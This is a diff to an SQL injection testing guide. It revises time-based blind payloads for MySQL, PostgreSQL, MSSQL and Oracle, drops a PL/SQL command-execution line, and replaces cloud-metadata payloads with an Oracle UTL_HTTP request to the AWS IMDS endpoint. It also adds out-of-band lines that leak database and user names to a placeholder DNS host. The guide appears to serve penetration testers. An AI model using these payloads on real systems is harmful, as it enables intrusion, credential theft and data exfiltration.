@@ -120,9 +120,9 @@ Do not report
 
   ```sql
   MySQL: ' OR SLEEP(5) --
-  PostgreSQL: ' OR pg_sleep(5) --
+  PostgreSQL: ' OR 1=(SELECT 1 FROM pg_sleep(5)) --      (pg_sleep alone after OR is a type error)
   MSSQL: ' WAITFOR DELAY '0:0:5' --
-  Oracle: '; BEGIN DBMS_LOCK.SLEEP(5); END; --
+  Oracle: ' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5) --      (no stacked statements in Oracle)
 
   ```
 
@@ -336,7 +336,6 @@ knex('users').whereRaw('name = ?', [user])
   ```
 - **PL/SQL Execution**:
   ```
-  ' BEGIN DBMS_JAVA.RUNJAVA('java.lang.Runtime.getRuntime().exec(''cmd.exe /c dir'')'); END; --
   ```
 
 ### NoSQL Injection
@@ -402,17 +401,10 @@ knex('users').whereRaw('name = ?', [user])
 
 #### Cloud Metadata Access via SQLi
 
-- **AWS IMDSv2** (requires token, harder via SQLi):
+MySQL `LOAD_FILE` reads a file path on the server, never a URL. It needs a database that can speak HTTP:
 
-  ```sql
-  -- Older IMDSv1 still works in legacy environments
-  ' UNION SELECT LOAD_FILE('http://169.254.169.254/latest/meta-data/iam/security-credentials/role-name') --
-  ```
-
-- **Azure Instance Metadata**:
-  ```sql
-  ' UNION SELECT LOAD_FILE('http://169.254.169.254/metadata/instance?api-version=2021-02-01') --
-  ```
+- Oracle, where the user may use UTL_HTTP and the network ACL allows it: `' UNION SELECT UTL_HTTP.REQUEST('http://169.254.169.254/latest/meta-data/') FROM dual --`
+- It sends a plain GET, so it reaches AWS IMDSv1 only: IMDSv2, Azure and GCP want a header.
 
 ### Supply Chain & Dependency Risks
 
@@ -811,3 +803,11 @@ fields @timestamp, @message
   # Automated monitoring
   gh api /advisories --jq '.[] | select(.summary | contains("SQL injection"))'
   ```
+
+## Also: out of band, PDO, PostgreSQL rights, sqlmap
+- No delay and no difference (queues, second order): one name of yours per parameter. MySQL on Windows LOAD_FILE(concat('\\\\',database(),'.YOURS\\a')); MSSQL exec master..xp_dirtree '//x.YOURS/a' or
+  fn_xe_file_target_read_file with a UNC path; Oracle UTL_INADDR.GET_HOST_ADDRESS((SELECT user FROM dual)||'.YOURS'); PostgreSQL COPY ... TO PROGRAM (superuser, ask).
+- PHP PDO with emulated statements (the default for MySQL), PHP 8.3 and older: a column name in backticks plus a bound value: col=%3f%23%00 and look for an SQL error.
+- Names of columns and tables and ASC/DESC can't be bound: test those places also where values are safe.
+- PostgreSQL: $$text$$ needs no quote. Rights that are code or files: pg_execute_server_program, pg_read_server_files. Report, change no setting.
+- sqlmap --risk=3 uses OR: in an UPDATE it changes every row. Stay at risk 1, and use -r request.txt with your login.
